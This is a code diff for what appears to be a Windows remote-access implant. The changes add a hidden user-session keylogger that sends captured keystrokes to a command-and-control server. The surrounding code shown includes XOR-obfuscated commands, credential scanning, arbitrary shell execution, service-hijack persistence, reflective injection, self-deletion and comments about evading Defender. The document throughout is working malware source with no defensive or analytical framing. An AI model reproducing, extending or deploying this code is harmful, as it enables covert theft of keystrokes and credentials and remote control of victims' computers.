@@ -6,12 +6,14 @@
 #include <stdlib.h>
 #include <string.h>
 #include <limits.h>
+#include <stdint.h>
 
 #include "../include/keylog.h"
 #include "../include/credscan.h"
 #include "xor.h"
 #include "modules/config/config.h"
 #include "modules/fivenine/fivenine.h"
+#include "modules/handoff/handoff.h"
 #include "modules/injection/injection.h"
 #include "modules/whiterose/whiterose.h"
 
@@ -59,9 +61,11 @@ enum {
     FS_PORT_MAX = 65535,
     FS_BEACON_EXTRA = 8,
     FS_SHELLEXEC_MIN_SUCCESS = 32,
-    FS_KEYLOG_SECONDS = 10U,
     FS_XOR_KEY = 0x42,
-    FS_PAYLOAD_XOR_KEY = 0x5A
+    FS_PAYLOAD_XOR_KEY = 0x5A,
+    FS_KEYLOG_POLL_MS = 200,
+    FS_KEYLOG_FLUSH_MS = 30000,
+    FS_KEYLOG_CAP_MS = 900000
 };
 
 /*
@@ -86,6 +90,8 @@ static const unsigned char FS_E_WEBCACHE[26] = {0x17, 0x33, 0x39, 0x28, 0x35, 0x
                                                 0x2E, 0x06, 0x0D, 0x33, 0x34, 0x3E, 0x35, 0x2D,
                                                 0x29, 0x06, 0x0D, 0x3F, 0x38, 0x19, 0x3B, 0x39,
                                                 0x32, 0x3F};
+static const unsigned char FS_E_KEYLOG_MODE[8] = {0x77, 0x77, 0x31, 0x3F, 0x23, 0x36, 0x35, 0x3D};
+static const unsigned char FS_E_MUTEX[9] = {0x3C, 0x29, 0x77, 0x31, 0x3F, 0x23, 0x36, 0x35, 0x3D};
 
 static bool fs_decode_str(char *out, size_t out_len, const unsigned char *encoded,
                           size_t encoded_len) {
@@ -93,8 +99,11 @@ static bool fs_decode_str(char *out, size_t out_len, const unsigned char *encode
 }
 #endif /* !BUILD_DLL */
 
-#ifdef BUILD_DLL
-
+/*
+ * Shared C2 client context. The agent (DLL) and the user-session keylog helper
+ * (EXE) each own one, so the helper posts its keystrokes over the same WinHTTP
+ * client without duplicating the transport.
+ */
 typedef struct fs_agent_ctx_s {
     char dll_path[MAX_PATH];
     char dll_dir[MAX_PATH];
@@ -106,12 +115,24 @@ typedef struct fs_agent_ctx_s {
     HINTERNET http_session;
 } fs_agent_ctx_s;
 
+/*
+ * Whether a command handler produced its own result over the wire (async) or
+ * needs the agent to post @p output as the ack.
+ */
+typedef enum fs_command_result_e {
+    FS_CMD_DONE = 0,
+    FS_CMD_ASYNC = 1
+} fs_command_result_e;
+
+#ifdef BUILD_DLL
+
 typedef struct fs_service_state_s {
     SERVICE_STATUS_HANDLE status_handle;
     HANDLE stop_event;
 } fs_service_state_s;
 
-typedef void (*fs_command_handler)(fs_agent_ctx_s *ctx, char *output, size_t output_len);
+typedef fs_command_result_e (*fs_command_handler)(fs_agent_ctx_s *ctx, char *output,
+                                                  size_t output_len);
 
 typedef struct fs_command_s {
     const unsigned char *encoded;
@@ -139,6 +160,9 @@ extern IMAGE_DOS_HEADER __ImageBase;
 /* XOR-encoded commands; they never appear in clear text in the binary. */
 static const unsigned char FS_CMD_KEYLOG[] = {'K' ^ FS_XOR_KEY, 'E' ^ FS_XOR_KEY, 'Y' ^ FS_XOR_KEY,
                                               'L' ^ FS_XOR_KEY, 'O' ^ FS_XOR_KEY, 'G' ^ FS_XOR_KEY};
+static const unsigned char FS_CMD_KEYLOGSTOP[] = {
+    'K' ^ FS_XOR_KEY, 'E' ^ FS_XOR_KEY, 'Y' ^ FS_XOR_KEY, 'L' ^ FS_XOR_KEY, 'O' ^ FS_XOR_KEY,
+    'G' ^ FS_XOR_KEY, 'S' ^ FS_XOR_KEY, 'T' ^ FS_XOR_KEY, 'O' ^ FS_XOR_KEY, 'P' ^ FS_XOR_KEY};
 static const unsigned char FS_CMD_SVC_PERSIST[] = {
     'S' ^ FS_XOR_KEY, 'V' ^ FS_XOR_KEY, 'C' ^ FS_XOR_KEY, '_' ^ FS_XOR_KEY,
     'P' ^ FS_XOR_KEY, 'E' ^ FS_XOR_KEY, 'R' ^ FS_XOR_KEY, 'S' ^ FS_XOR_KEY,
@@ -150,6 +174,9 @@ static const unsigned char FS_CMD_SVC_UNPERSIST[] = {
 static const unsigned char FS_CMD_CREDSCAN[] = {
     'C' ^ FS_XOR_KEY, 'R' ^ FS_XOR_KEY, 'E' ^ FS_XOR_KEY, 'D' ^ FS_XOR_KEY,
     'S' ^ FS_XOR_KEY, 'C' ^ FS_XOR_KEY, 'A' ^ FS_XOR_KEY, 'N' ^ FS_XOR_KEY};
+static const unsigned char FS_CMD_KEYLOGDIE[] = {
+    'K' ^ FS_XOR_KEY, 'E' ^ FS_XOR_KEY, 'Y' ^ FS_XOR_KEY, 'L' ^ FS_XOR_KEY, 'O' ^ FS_XOR_KEY,
+    'G' ^ FS_XOR_KEY, 'D' ^ FS_XOR_KEY, 'I' ^ FS_XOR_KEY, 'E' ^ FS_XOR_KEY};
 #endif /* BUILD_DLL */
 
 static bool fs_copy_string(char *dst, size_t dst_len, const char *src) {
@@ -184,40 +211,6 @@ static bool fs_get_dir(char *out, size_t out_len, const char *path) {
 
     *last_slash = '\0';
     return true;
-}
-
-#ifdef BUILD_DLL
-
-static bool fs_command_matches(const char *command, const unsigned char *encoded,
-                               size_t encoded_len) {
-    if (command == NULL || encoded == NULL || encoded_len == 0U ||
-        encoded_len >= (size_t)FS_COMMAND_MAX) {
-        return false;
-    }
-
-    char decoded[FS_COMMAND_MAX] = {0};
-    memcpy(decoded, encoded, encoded_len);
-    wr_xor_copy(decoded, decoded, encoded_len, (unsigned char)FS_XOR_KEY);
-
-    if (strncmp(command, decoded, encoded_len) != 0) {
-        return false;
-    }
-
-    return command[encoded_len] == '\0' || command[encoded_len] == ' ';
-}
-
-static HMODULE fs_current_module(void) {
-    return (HMODULE)&__ImageBase;
-}
-
-static bool fs_get_dll_path(char *out, size_t out_len) {
-    if (out == NULL || out_len == 0U || out_len > (size_t)MAXDWORD) {
-        return false;
-    }
-
-    const DWORD written =
-        GetModuleFileNameA(fs_current_module(), out, (DWORD)out_len);
-    return written != 0U && (size_t)written < out_len;
 }
 
 /* Decode the XOR-obfuscated C2 host embedded at build time (key FS_C2_XOR_KEY). */
@@ -274,36 +267,33 @@ static bool fs_agent_load_config(fs_agent_ctx_s *ctx) {
     return false;
 }
 
-static bool fs_agent_init(fs_agent_ctx_s *ctx) {
-    if (ctx == NULL) {
+/* FNV-1a 32-bit hash; stable across processes so every component of the same
+ * machine derives the same agent id. */
+static const uint32_t FS_FNV1A_OFFSET = 2166136261U;
+static const uint32_t FS_FNV1A_PRIME = 16777619U;
+
+static uint32_t fs_fnv1a(const char *text) {
+    uint32_t hash = FS_FNV1A_OFFSET;
+    for (; *text != '\0'; text++) {
+        const uint32_t byte = (uint32_t)(uint8_t)*text;
+        hash ^= byte;
+        hash *= FS_FNV1A_PRIME;
+    }
+    return hash;
+}
+
+/* Build a deterministic agent id from the machine name. The SYSTEM agent and
+ * the user-session helper share one id, so the helper's direct /result posts
+ * land in the slot the operator is watching. */
+static bool fs_agent_id_build(char *out, size_t out_len) {
+    char computer[FS_C2_ADDR_MAX] = {0};
+    DWORD size = (DWORD)sizeof(computer);
+    if (!GetComputerNameA(computer, &size)) {
         return false;
     }
-
-    memset(ctx, 0, sizeof(*ctx));
-
-    /*
-     * When the DLL is reflectively mapped there is no on-disk image, so
-     * GetModuleFileNameA has no entry for it and returns zero. Continue with
-     * an empty path: config loading falls back to the embedded C2 host.
-     */
-    (void)fs_get_dll_path(ctx->dll_path, sizeof(ctx->dll_path));
-    if (ctx->dll_path[0] != '\0') {
-        (void)fs_get_dir(ctx->dll_dir, sizeof(ctx->dll_dir), ctx->dll_path);
-    }
-
-    const int written = snprintf(ctx->agent_id, sizeof(ctx->agent_id), "agent-%lu",
-                                 (unsigned long)GetCurrentProcessId());
-    if (written < 0 || (size_t)written >= sizeof(ctx->agent_id)) {
-        return false;
-    }
-
-    (void)fs_agent_load_config(ctx);
-
-    if (!fs_traffic_key_decode(ctx->traffic_key, sizeof(ctx->traffic_key))) {
-        return false;
-    }
-    ctx->traffic_key_len = strlen(ctx->traffic_key);
-    return true;
+    const uint32_t hash = fs_fnv1a(computer);
+    const int written = snprintf(out, out_len, "agent-%08lX", (unsigned long)hash);
+    return written >= 0 && (size_t)written < out_len;
 }
 
 /** WinHTTP user agent: a neutral browser string blends better than the tool name. */
@@ -394,6 +384,100 @@ static bool fs_http_post(fs_agent_ctx_s *ctx, const wchar_t *path,
     return true;
 }
 
+#ifndef BUILD_DLL
+/*
+ * Initialize a shared client context for the keylog helper: load the C2 config
+ * from @p dir, derive the shared agent id, decode the traffic key, and open the
+ * WinHTTP session. The agent uses the same pieces through fs_agent_init().
+ */
+static bool fs_http_client_init(fs_agent_ctx_s *ctx, const char *dir) {
+    if (ctx == NULL || dir == NULL || dir[0] == '\0') {
+        return false;
+    }
+
+    memset(ctx, 0, sizeof(*ctx));
+    if (!fs_copy_string(ctx->dll_dir, sizeof(ctx->dll_dir), dir)) {
+        return false;
+    }
+    if (!fs_agent_id_build(ctx->agent_id, sizeof(ctx->agent_id))) {
+        return false;
+    }
+    (void)fs_agent_load_config(ctx);
+    if (ctx->c2_addr[0] == '\0') {
+        return false;
+    }
+    if (!fs_traffic_key_decode(ctx->traffic_key, sizeof(ctx->traffic_key))) {
+        return false;
+    }
+    ctx->traffic_key_len = strlen(ctx->traffic_key);
+    return fs_http_open(ctx);
+}
+#endif /* !BUILD_DLL */
+
+#ifdef BUILD_DLL
+
+static bool fs_command_matches(const char *command, const unsigned char *encoded,
+                               size_t encoded_len) {
+    if (command == NULL || encoded == NULL || encoded_len == 0U ||
+        encoded_len >= (size_t)FS_COMMAND_MAX) {
+        return false;
+    }
+
+    char decoded[FS_COMMAND_MAX] = {0};
+    memcpy(decoded, encoded, encoded_len);
+    wr_xor_copy(decoded, decoded, encoded_len, (unsigned char)FS_XOR_KEY);
+
+    if (strncmp(command, decoded, encoded_len) != 0) {
+        return false;
+    }
+
+    return command[encoded_len] == '\0' || command[encoded_len] == ' ';
+}
+
+static HMODULE fs_current_module(void) {
+    return (HMODULE)&__ImageBase;
+}
+
+static bool fs_get_dll_path(char *out, size_t out_len) {
+    if (out == NULL || out_len == 0U || out_len > (size_t)MAXDWORD) {
+        return false;
+    }
+
+    const DWORD written =
+        GetModuleFileNameA(fs_current_module(), out, (DWORD)out_len);
+    return written != 0U && (size_t)written < out_len;
+}
+
+static bool fs_agent_init(fs_agent_ctx_s *ctx) {
+    if (ctx == NULL) {
+        return false;
+    }
+
+    memset(ctx, 0, sizeof(*ctx));
+
+    /*
+     * When the DLL is reflectively mapped there is no on-disk image, so
+     * GetModuleFileNameA has no entry for it and returns zero. Continue with
+     * an empty path: config loading falls back to the embedded C2 host.
+     */
+    (void)fs_get_dll_path(ctx->dll_path, sizeof(ctx->dll_path));
+    if (ctx->dll_path[0] != '\0') {
+        (void)fs_get_dir(ctx->dll_dir, sizeof(ctx->dll_dir), ctx->dll_path);
+    }
+
+    if (!fs_agent_id_build(ctx->agent_id, sizeof(ctx->agent_id))) {
+        return false;
+    }
+
+    (void)fs_agent_load_config(ctx);
+
+    if (!fs_traffic_key_decode(ctx->traffic_key, sizeof(ctx->traffic_key))) {
+        return false;
+    }
+    ctx->traffic_key_len = strlen(ctx->traffic_key);
+    return true;
+}
+
 /*
  * Persistence is installed by the elevated loader (fs_loader_run), not from
  * the injected agent: the runas/UAC elevation path blocks from a reflectively
@@ -423,43 +507,107 @@ static const unsigned char FS_MSG_SVC_UNPERSIST[62] = {
     0x33, 0x29, 0x2E, 0x7A, 0x3F, 0x36, 0x3F, 0x2C,
     0x3B, 0x2E, 0x3F, 0x3E, 0x73, 0x50
 };
+static const unsigned char FS_MSG_KEYLOG_NO_HELPER[28] = {
+    0x01, 0x31, 0x3F, 0x23, 0x36, 0x35, 0x3D, 0x60, 0x7A, 0x32, 0x3F, 0x36,
+    0x2A, 0x3F, 0x28, 0x7A, 0x2F, 0x34, 0x3B, 0x2C, 0x3B, 0x33, 0x36, 0x3B,
+    0x38, 0x36, 0x3F, 0x07
+};
+static const unsigned char FS_MSG_KEYLOG_REMOVED[24] = {
+    0x01, 0x31, 0x3F, 0x23, 0x36, 0x35, 0x3D, 0x60, 0x7A, 0x32, 0x3F, 0x36,
+    0x2A, 0x3F, 0x28, 0x7A, 0x28, 0x3F, 0x37, 0x35, 0x2C, 0x3F, 0x3E, 0x07
+};
 
-static void fs_cmd_svc_persist(fs_agent_ctx_s *ctx, char *output, size_t output_len) {
+static fs_command_result_e fs_cmd_svc_persist(fs_agent_ctx_s *ctx, char *output,
+                                              size_t output_len) {
     (void)ctx;
     (void)wr_decode_string(output, output_len, FS_MSG_SVC_PERSIST,
                            sizeof(FS_MSG_SVC_PERSIST), FS_MSG_KEY, sizeof(FS_MSG_KEY));
+    return FS_CMD_DONE;
 }
 
-static void fs_cmd_svc_unpersist(fs_agent_ctx_s *ctx, char *output, size_t output_len) {
+static fs_command_result_e fs_cmd_svc_unpersist(fs_agent_ctx_s *ctx, char *output,
+                                                size_t output_len) {
     (void)ctx;
     (void)wr_decode_string(output, output_len, FS_MSG_SVC_UNPERSIST,
                            sizeof(FS_MSG_SVC_UNPERSIST), FS_MSG_KEY, sizeof(FS_MSG_KEY));
+    return FS_CMD_DONE;
 }
 
-static void fs_cmd_keylog(fs_agent_ctx_s *ctx, char *output, size_t output_len) {
-    (void)ctx;
-    const char *keys = keylog_start(FS_KEYLOG_SECONDS);
-    (void)snprintf(output, output_len, "%s", keys != NULL ? keys : "[keylog failed]");
+static fs_command_result_e fs_cmd_keylog(fs_agent_ctx_s *ctx, char *output,
+                                         size_t output_len) {
+    /* Interactive agent: capture locally and post the result synchronously. */
+    if (injection_is_active_session()) {
+        if (keylog_is_active()) {
+            (void)keylog_get(output, output_len);
+        } else {
+            (void)snprintf(output, output_len, "%s", keylog_start());
+        }
+        return FS_CMD_DONE;
+    }
+
+    /* Session 0: signal the helper; it posts its keystrokes directly. */
+    if (ctx == NULL || ctx->dll_dir[0] == '\0') {
+        (void)wr_decode_string(output, output_len, FS_MSG_KEYLOG_NO_HELPER,
+                               sizeof(FS_MSG_KEYLOG_NO_HELPER), FS_MSG_KEY, sizeof(FS_MSG_KEY));
+        return FS_CMD_DONE;
+    }
+    handoff_signal_clear(ctx->dll_dir, HANDOFF_SIG_STOP);
+    (void)handoff_signal(ctx->dll_dir, HANDOFF_SIG_START);
+    output[0] = '\0';
+    return FS_CMD_ASYNC;
 }
 
-static void fs_cmd_credscan(fs_agent_ctx_s *ctx, char *output, size_t output_len) {
+static fs_command_result_e fs_cmd_keylog_stop(fs_agent_ctx_s *ctx, char *output,
+                                              size_t output_len) {
+    if (injection_is_active_session()) {
+        (void)keylog_stop(output, output_len);
+        return FS_CMD_DONE;
+    }
+
+    if (ctx == NULL || ctx->dll_dir[0] == '\0') {
+        (void)wr_decode_string(output, output_len, FS_MSG_KEYLOG_NO_HELPER,
+                               sizeof(FS_MSG_KEYLOG_NO_HELPER), FS_MSG_KEY, sizeof(FS_MSG_KEY));
+        return FS_CMD_DONE;
+    }
+
+    (void)handoff_signal(ctx->dll_dir, HANDOFF_SIG_STOP);
+    output[0] = '\0';
+    return FS_CMD_ASYNC;
+}
+
+static fs_command_result_e fs_cmd_keylog_die(fs_agent_ctx_s *ctx, char *output,
+                                             size_t output_len) {
+    if (ctx == NULL || ctx->dll_dir[0] == '\0') {
+        (void)wr_decode_string(output, output_len, FS_MSG_KEYLOG_NO_HELPER,
+                               sizeof(FS_MSG_KEYLOG_NO_HELPER), FS_MSG_KEY, sizeof(FS_MSG_KEY));
+        return FS_CMD_DONE;
+    }
+    (void)handoff_signal(ctx->dll_dir, HANDOFF_SIG_DIE);
+    (void)wr_decode_string(output, output_len, FS_MSG_KEYLOG_REMOVED,
+                           sizeof(FS_MSG_KEYLOG_REMOVED), FS_MSG_KEY, sizeof(FS_MSG_KEY));
+    return FS_CMD_DONE;
+}
+
+static fs_command_result_e fs_cmd_credscan(fs_agent_ctx_s *ctx, char *output,
+                                           size_t output_len) {
     (void)ctx;
     if (scan_credentials(output, output_len) != 0) {
         (void)snprintf(output, output_len, "[credscan failed]");
     }
+    return FS_CMD_DONE;
 }
 
-static void fs_cmd_shell(fs_agent_ctx_s *ctx, const char *command, char *output,
-                         size_t output_len) {
+static fs_command_result_e fs_cmd_shell(fs_agent_ctx_s *ctx, const char *command, char *output,
+                                        size_t output_len) {
     (void)ctx;
     if (command == NULL || output == NULL || output_len == 0U) {
-        return;
+        return FS_CMD_DONE;
     }
 
     FILE *pipe = _popen(command, "r");
     if (pipe == NULL) {
         (void)snprintf(output, output_len, "[!] Execution error\n");
-        return;
+        return FS_CMD_DONE;
     }
 
     char line[FS_LINE_MAX] = {0};
@@ -474,25 +622,27 @@ static void fs_cmd_shell(fs_agent_ctx_s *ctx, const char *command, char *output,
     }
 
     (void)_pclose(pipe);
+    return FS_CMD_DONE;
 }
 
-static void fs_dispatch_command(fs_agent_ctx_s *ctx, const char *command, char *output,
-                                size_t output_len) {
+static fs_command_result_e fs_dispatch_command(fs_agent_ctx_s *ctx, const char *command,
+                                               char *output, size_t output_len) {
     static const fs_command_s commands[] = {
-        {FS_CMD_KEYLOG, sizeof(FS_CMD_KEYLOG) - 1U, fs_cmd_keylog},
-        {FS_CMD_SVC_PERSIST, sizeof(FS_CMD_SVC_PERSIST) - 1U, fs_cmd_svc_persist},
-        {FS_CMD_SVC_UNPERSIST, sizeof(FS_CMD_SVC_UNPERSIST) - 1U, fs_cmd_svc_unpersist},
-        {FS_CMD_CREDSCAN, sizeof(FS_CMD_CREDSCAN) - 1U, fs_cmd_credscan},
+        {FS_CMD_KEYLOG, sizeof(FS_CMD_KEYLOG), fs_cmd_keylog},
+        {FS_CMD_KEYLOGSTOP, sizeof(FS_CMD_KEYLOGSTOP), fs_cmd_keylog_stop},
+        {FS_CMD_KEYLOGDIE, sizeof(FS_CMD_KEYLOGDIE), fs_cmd_keylog_die},
+        {FS_CMD_SVC_PERSIST, sizeof(FS_CMD_SVC_PERSIST), fs_cmd_svc_persist},
+        {FS_CMD_SVC_UNPERSIST, sizeof(FS_CMD_SVC_UNPERSIST), fs_cmd_svc_unpersist},
+        {FS_CMD_CREDSCAN, sizeof(FS_CMD_CREDSCAN), fs_cmd_credscan},
     };
 
     for (size_t i = 0U; i < sizeof(commands) / sizeof(commands[0]); i++) {
         if (fs_command_matches(command, commands[i].encoded, commands[i].encoded_len)) {
-            commands[i].handler(ctx, output, output_len);
-            return;
+            return commands[i].handler(ctx, output, output_len);
         }
     }
 
-    fs_cmd_shell(ctx, command, output, output_len);
+    return fs_cmd_shell(ctx, command, output, output_len);
 }
 
 static bool fs_agent_session(fs_agent_ctx_s *ctx) {
@@ -517,7 +667,15 @@ static bool fs_agent_session(fs_agent_ctx_s *ctx) {
         }
 
         memset(output, 0, sizeof(output));
-        fs_dispatch_command(ctx, command, output, sizeof(output));
+        const fs_command_result_e cmd_result =
+            fs_dispatch_command(ctx, command, output, sizeof(output));
+
+        /* Async commands (session-0 keylog) post their own result; skip the
+         * ack so the helper's direct /result post is what the operator sees. */
+        if (cmd_result == FS_CMD_ASYNC) {
+            Sleep((DWORD)FS_BEACON_INTERVAL_MS);
+            continue;
+        }
 
         memset(result, 0, sizeof(result));
         const int result_len =
@@ -561,13 +719,6 @@ static DWORD WINAPI fs_agent_run(LPVOID parameter) {
 
 #ifndef BUILD_DLL
 static const unsigned char FS_E_DOT_ENC[4] = {0x74, 0x3F, 0x34, 0x39};
-
-static const unsigned char FS_E_INJ_FAIL[30] = {0x13, 0x34, 0x30, 0x3F, 0x39, 0x2E, 0x33,
-                                                0x35, 0x34, 0x7A, 0x3C, 0x28, 0x35, 0x37, 0x7A,
-                                                0x0D, 0x3F, 0x38, 0x19, 0x3B, 0x39, 0x32, 0x3F,
-                                                0x7A, 0x3C, 0x3B, 0x33, 0x36, 0x3F, 0x3E};
-
-
 
 static void fs_show_error(const char *message) {
     if (message != NULL) {
@@ -778,6 +929,136 @@ static void fs_debug_log(const char *msg) {
     fclose(file);
 }
 
+/*
+ * Schedule the running helper image for deletion at next reboot. A running
+ * executable cannot be removed immediately, so defer to reboot (self-cleanup).
+ */
+static void fs_helper_self_delete(void) {
+    char self[MAX_PATH] = {0};
+    const DWORD written = GetModuleFileNameA(NULL, self, (DWORD)sizeof(self));
+    if (written == 0U || (size_t)written >= sizeof(self)) {
+        return;
+    }
+    (void)MoveFileExA(self, NULL, MOVEFILE_DELAY_UNTIL_REBOOT);
+}
+
+/* Post one captured batch to the C2 under the shared agent id. */
+static bool fs_keylog_helper_send(fs_agent_ctx_s *ctx, const char *text) {
+    char result[FS_OUTPUT_MAX + FS_RESULT_EXTRA] = {0};
+    const int result_len = snprintf(result, sizeof(result), "%s %s", ctx->agent_id, text);
+    if (result_len < 0 || (size_t)result_len >= sizeof(result)) {
+        return false;
+    }
+    char resp[FS_STATUS_LINE_MAX] = {0};
+    return fs_http_post(ctx, L"/result", result, (size_t)result_len,
+                        resp, sizeof(resp), NULL);
+}
+
+/*
+ * Post a "[kl]" status line to the C2 so the operator can trace the helper
+ * live over HTTP, without a local log file that would leave an artifact.
+ */
+static void fs_keylog_helper_log(fs_agent_ctx_s *ctx, const char *msg) {
+    char line[FS_STATUS_LINE_MAX] = {0};
+    const int written = snprintf(line, sizeof(line), "[kl] %s", msg);
+    if (written < 0 || (size_t)written >= sizeof(line)) {
+        return;
+    }
+    (void)fs_keylog_helper_send(ctx, line);
+}
+
+/*
+ * User-session keylog helper: wait for a start signal, capture, and send each
+ * batch directly to the C2 (on Enter, on a periodic safety timer, and on the
+ * stop signal). A die signal makes it self-delete and exit. result.dat is only
+ * a local backup when a send fails.
+ */
+static int fs_keylog_helper_run(const char *folder) {
+    if (folder == NULL || folder[0] == '\0') {
+        return 1;
+    }
+
+    /*
+     * Singleton: re-running the loader spawns another helper, so a second
+     * instance must not start. The named mutex is held for the whole process
+     * lifetime (the OS releases it on exit).
+     */
+    char mutex_name[16] = {0};
+    if (!fs_decode_str(mutex_name, sizeof(mutex_name), FS_E_MUTEX, sizeof(FS_E_MUTEX))) {
+        return 1;
+    }
+    HANDLE singleton = CreateMutexA(NULL, TRUE, mutex_name);
+    if (singleton == NULL || GetLastError() == ERROR_ALREADY_EXISTS) {
+        if (singleton != NULL) {
+            CloseHandle(singleton);
+        }
+        return 0;
+    }
+
+    fs_agent_ctx_s ctx = {0};
+    if (!fs_http_client_init(&ctx, folder)) {
+        fs_debug_log("keylog helper: client init FAILED");
+        return 1;
+    }
+
+    for (;;) {
+        if (handoff_signal_exists(folder, HANDOFF_SIG_DIE)) {
+            break;
+        }
+        if (!handoff_signal_exists(folder, HANDOFF_SIG_START)) {
+            Sleep((DWORD)FS_KEYLOG_POLL_MS);
+            continue;
+        }
+
+        handoff_signal_clear(folder, HANDOFF_SIG_START);
+        handoff_signal_clear(folder, HANDOFF_SIG_STOP);
+        handoff_result_clear(folder);
+
+        const char *start_msg = keylog_start();
+        if (!keylog_is_active()) {
+            if (start_msg != NULL) {
+                (void)fs_keylog_helper_send(&ctx, start_msg);
+            }
+            continue;
+        }
+
+        const DWORD begin = GetTickCount();
+        DWORD last_flush = begin;
+        while (!handoff_signal_exists(folder, HANDOFF_SIG_STOP) &&
+               !handoff_signal_exists(folder, HANDOFF_SIG_DIE)) {
+            if (GetTickCount() - begin > (DWORD)FS_KEYLOG_CAP_MS) {
+                break;
+            }
+            const bool flush_now =
+                keylog_flush_pending() ||
+                (GetTickCount() - last_flush >= (DWORD)FS_KEYLOG_FLUSH_MS);
+            if (flush_now) {
+                char chunk[FS_OUTPUT_MAX] = {0};
+                const size_t drained = keylog_drain(chunk, sizeof(chunk));
+                if (drained > 0U) {
+                    if (!fs_keylog_helper_send(&ctx, chunk)) {
+                        (void)handoff_result_write(folder, chunk);
+                        fs_keylog_helper_log(&ctx, "send FAILED -> backup");
+                    }
+                    last_flush = GetTickCount();
+                }
+            }
+            Sleep((DWORD)FS_KEYLOG_POLL_MS);
+        }
+
+        char captured[FS_OUTPUT_MAX] = {0};
+        const size_t captured_len = keylog_drain(captured, sizeof(captured));
+        if (captured_len > 0U && !fs_keylog_helper_send(&ctx, captured)) {
+            (void)handoff_result_write(folder, captured);
+        }
+        (void)keylog_stop(captured, sizeof(captured));
+        handoff_signal_clear(folder, HANDOFF_SIG_STOP);
+    }
+
+    fs_helper_self_delete();
+    return 0;
+}
+
 static int fs_loader_run(const fs_loader_paths_s *paths) {
     if (paths == NULL) {
         return 1;
@@ -796,9 +1077,9 @@ static int fs_loader_run(const fs_loader_paths_s *paths) {
     fs_debug_log("run: payload ok");
 
     /*
-     * Stage the persistence helper and its encrypted payload for a later
-     * SVC_PERSIST. Best-effort: a failure here does not affect the fileless
-     * initial injection below.
+     * Stage the persistence helper executable and its encrypted payload. The
+     * staged executable is later spawned as the dormant user-session keylog
+     * helper. Best-effort: a failure here only affects staging.
      */
     {
         char msg[FS_STATUS_LINE_MAX] = {0};
@@ -844,22 +1125,40 @@ static int fs_loader_run(const fs_loader_paths_s *paths) {
         fs_debug_log(msg);
     }
 
-    char err_msg[64] = {0};
-    if (!fs_decode_str(err_msg, sizeof(err_msg), FS_E_INJ_FAIL, sizeof(FS_E_INJ_FAIL))) {
-        free(payload);
-        return 1;
-    }
-
-    const DWORD pid = injection_target_select();
-    int result = 0;
-    if (pid == 0U || injection_reflective(pid, payload, (size_t)payload_size) != INJECTION_OK) {
-        fs_show_error(err_msg);
-        result = 1;
+    /*
+     * Spawn the user-session keylog helper from this (session 1) process. A
+     * normal CreateProcess stays in the same session, so no cross-session
+     * injection or token manipulation is needed (both are flagged by Defender).
+     * The helper stays dormant until the operator sends KEYLOG.
+     */
+    if (copied_self) {
+        char keylog_mode[16] = {0};
+        char cmdline[FS_LOADER_PATH_MAX + MAX_PATH + 64] = {0};
+        const int cmd_written =
+            fs_decode_str(keylog_mode, sizeof(keylog_mode), FS_E_KEYLOG_MODE,
+                          sizeof(FS_E_KEYLOG_MODE))
+                ? snprintf(cmdline, sizeof(cmdline), "\"%s\" %s \"%s\"", paths->hidden_exe,
+                           keylog_mode, paths->folder)
+                : -1;
+        if (cmd_written > 0 && (size_t)cmd_written < sizeof(cmdline)) {
+            STARTUPINFOA si = {0};
+            si.cb = sizeof(si);
+            PROCESS_INFORMATION pi = {0};
+            if (CreateProcessA(NULL, cmdline, NULL, NULL, FALSE, 0U, NULL, NULL, &si, &pi)) {
+                CloseHandle(pi.hThread);
+                CloseHandle(pi.hProcess);
+                fs_debug_log("run: keylog helper spawned");
+            } else {
+                fs_debug_log("run: keylog helper spawn FAILED");
+            }
+        } else {
+            fs_debug_log("run: keylog helper cmdline build FAILED");
+        }
     }
 
     free(payload);
     payload = NULL;
-    return result;
+    return 0;
 }
 
 static bool fs_write_status_file(const char *dll_path, int status, const char *info) {
@@ -909,9 +1208,8 @@ static int fs_service_helper_run(const char *mode, const fs_loader_paths_s *path
 
     if (strcmp(mode, mode_persist) == 0) {
         /*
-         * The initial injection is fileless: the DLL is not on disk yet.
-         * Write it from the staged encrypted payload, then install the
-         * service pointing at it.
+         * The payload DLL is delivered encrypted and staged on disk only here,
+         * just before the service hijack points at it.
          */
         BYTE *payload = NULL;
         DWORD payload_size = 0U;
@@ -1020,6 +1318,14 @@ __declspec(dllexport) void WINAPI ServiceMain(DWORD argc, LPSTR *argv) {
 #ifndef BUILD_DLL
 int main(int argc, char **argv) {
     fs_hide_console();
+
+    char mode_keylog[16] = {0};
+    (void)fs_decode_str(mode_keylog, sizeof(mode_keylog), FS_E_KEYLOG_MODE,
+                        sizeof(FS_E_KEYLOG_MODE));
+    if (argc > 2 && strcmp(argv[1], mode_keylog) == 0) {
+        return fs_keylog_helper_run(argv[2]);
+    }
+
     fs_debug_log("main: start");
 
     fs_loader_paths_s paths = {0};
